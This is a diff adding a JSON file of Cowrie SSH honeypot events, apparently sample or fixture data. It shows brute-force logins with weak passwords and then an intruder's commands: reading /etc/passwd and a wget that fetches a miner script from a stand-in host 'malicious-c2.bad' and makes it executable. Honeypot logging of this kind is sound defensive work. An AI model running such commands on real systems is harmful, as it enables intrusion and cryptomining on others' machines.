@@ -1,0 +1,41 @@
+[
+  {
+    "eventid": "cowrie.login.failed",
+    "src_ip": "185.220.101.5",
+    "username": "root",
+    "password": "password123",
+    "timestamp": "2026-07-22T10:00:01Z"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "src_ip": "185.220.101.5",
+    "username": "admin",
+    "password": "admin123",
+    "timestamp": "2026-07-22T10:00:05Z"
+  },
+  {
+    "eventid": "cowrie.login.success",
+    "src_ip": "185.220.101.5",
+    "username": "root",
+    "password": "123456",
+    "timestamp": "2026-07-22T10:00:10Z"
+  },
+  {
+    "eventid": "cowrie.command.input",
+    "src_ip": "185.220.101.5",
+    "input": "whoami",
+    "timestamp": "2026-07-22T10:00:12Z"
+  },
+  {
+    "eventid": "cowrie.command.input",
+    "src_ip": "185.220.101.5",
+    "input": "cat /etc/passwd",
+    "timestamp": "2026-07-22T10:00:15Z"
+  },
+  {
+    "eventid": "cowrie.command.input",
+    "src_ip": "185.220.101.5",
+    "input": "wget http://malicious-c2.bad/miner.sh -O /tmp/miner.sh && chmod +x /tmp/miner.sh",
+    "timestamp": "2026-07-22T10:00:20Z"
+  }
+]
